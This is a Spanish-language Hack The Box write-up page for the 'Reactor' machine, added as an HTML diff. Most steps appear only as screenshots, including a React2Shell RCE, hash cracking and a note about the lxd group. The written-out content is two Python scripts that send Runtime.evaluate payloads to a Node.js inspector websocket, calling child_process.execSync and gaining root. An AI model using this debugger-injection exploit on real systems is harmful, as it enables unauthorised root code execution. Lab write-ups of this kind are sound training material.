@@ -1,0 +1,155 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Reactor - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Reactor, una máquina easy de Hack The Box con Active Directory, RCE.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Reactor</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-05-27">27 de mayo de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>6 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">RCE</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/reactor/reactor.png"
+              alt="Reactor"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/01.png" alt="22/tcp  open ssh OpenSSH 9.6p1 Ubuntu 3ubuntul3.16 (Ubuntu Linux; protocol 2.0)" width="1019" height="839" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/02.png" alt="http://10.129.5.19:3000 200 OK CountryRESERVEDZZ, HTML5, IP10.129.5.19, Script, Ti" width="1903" height="132" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/03.png" alt="O 8 Noseguro http://10.129.5.19:3000" width="1919" height="1014" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/04.png" alt="Framework Javascript" width="233" height="191" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/05.png" alt="usage: scanner.py -h (-u URL  -1 LIST) -t THREADS --timeout TIMEOUT -o OUTPUT --" width="1842" height="637" loading="lazy" decoding="async"></figure>
+          <p>Vulnerable a React2Shell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/06.png" alt="3 User-Agent: Mozilla/s.@ (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like G" width="793" height="601" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/07.png" alt="tcpdump: verbose output suppressed, use -vv.." width="1051" height="486" loading="lazy" decoding="async"></figure>
+          <p>Tenemos un RCE</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/08.png" alt="bash: cannot set terminal process group (1408): Inappropriate ioctl for device" width="1016" height="630" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/09.png" alt="node@reactor:/opt/reactor-app$ whoami" width="710" height="412" loading="lazy" decoding="async"></figure>
+          <p>Nos traemos esa base de datos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/10.png" alt="SQLite version 3.40.1 2022-12-28 14:03:47" width="871" height="310" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/11.png" alt="Enter up to 20 non-salted hashes, one per line:" width="1364" height="523" loading="lazy" decoding="async"></figure>
+          <p>La de engineer</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/12.png" alt="HUUECT Rat bl -7up L/t Rdi vl =dpps Ldat = ftdiil Ah = JURV/LLp/2Y. 4" width="669" height="243" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/13.png" alt="engineer@reactor:~$ curl 127.0.0.1:9229" width="488" height="137" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/14.png" alt="root" width="1526" height="75" loading="lazy" decoding="async"></figure>
+          <p>Veamos qué hace ese código</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/15.png" alt="' ke + TIUUE TIDUE 1200 USL £0 £1:09 1 CcupySlges" width="901" height="342" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/16.png" alt="User &amp; Groups: uid=1000(engineer) gid=1000(engineer) groups=1000(engineer),4(adm),24(cdrom" width="1360" height="68" loading="lazy" decoding="async"></figure>
+          <p>Estamos en el grupo lxd</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/17.png" alt="https://ubuntu.com/blog/dirty-frag-linux-vulnerability-fixes-available" width="886" height="184" loading="lazy" decoding="async"></figure>
+          <p>{</p>
+          <p>Vulnerable a dirtyFrag</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/18.png" alt="£920/82/47 10:01:01 Fo: FOLLFT" width="815" height="104" loading="lazy" decoding="async"></figure>
+          <p>Cada cierto tiempo se modifica el .csv</p>
+          <p>Entonces, como el worker corre como node --inspect podemos conectarnos al debugging</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/19.png" alt="devtools://devtools/bundled/js_app.html?experiments=true&amp;v8only=truesws=127.0.0.1:9229/54" width="1728" height="366" loading="lazy" decoding="async"></figure>
+          <p>Entonces, con ese UID, nosotros podemos tratar de conectarnos al debuggind</p>
+          <p>Y podemos correr este script que prueba varias alternativas de RCE</p>
+          <pre data-language=""><code>import websocket, json
+
+ws = websocket.create_connection("ws://127.0.0.1:9229/540d7567-9e7f-4fce-8806-cc9e5ee59b3b")
+
+payloads = [
+    # intento 1
+    "process.mainModule.require('child_process').execSync('id').toString()",
+    # intento 2
+    "process.binding('spawn_sync').spawn({file:'/bin/sh',args:['/bin/sh','-c','id'],stdio:[{type:'pipe'},{type:'pipe'},{type:'pipe'}]}).output[1].toString()",
+    # intento 3
+    "Object.getPrototypeOf(process.mainModule).constructor('return this')().process.mainModule.require('child_process').execSync('id').toString()",
+]
+
+for i, expr in enumerate(payloads, 1):
+    payload = {
+        "id": i,
+        "method": "Runtime.evaluate",
+        "params": {
+            "expression": expr,
+            "returnByValue": True
+        }
+    }
+    ws.send(json.dumps(payload))
+    resp = json.loads(ws.recv())
+    print(f"\n[{i}] {resp}")
+    if "exceptionDetails" not in resp.get("result", {}):
+        print(f"[+] Funcionó el intento {i}")
+        break</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/20.png" alt="1 {'id': 1, 'result': {'result': {'type': 'string', 'value': 'uid=0(root) gid=0(root) gr" width="1213" height="140" loading="lazy" decoding="async"></figure>
+          <pre data-language=""><code>import websocket, json
+
+ws = websocket.create_connection("ws://127.0.0.1:9229/540d7567-9e7f-4fce-8806-cc9e5ee59b3b")
+
+
+payload = {
+    "id": 1,
+    "method": "Runtime.evaluate",
+    "params": {
+        "expression": 'process.mainModule.require("child_process").execSync("id").toString()',
+        "returnByValue": True
+    }
+}
+ws.send(json.dumps(payload))
+resp = json.loads(ws.recv())
+print(f"\n{resp}")</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/reactor/21.png" alt="10.129.5.25 - - 27/May/2026 13:37:14 “GET / HTTP/1.1 connect to 10.10.14.31 from (UNK" width="1901" height="407" loading="lazy" decoding="async"></figure>
+        </div>
+  </article>
+</body>
+</html>
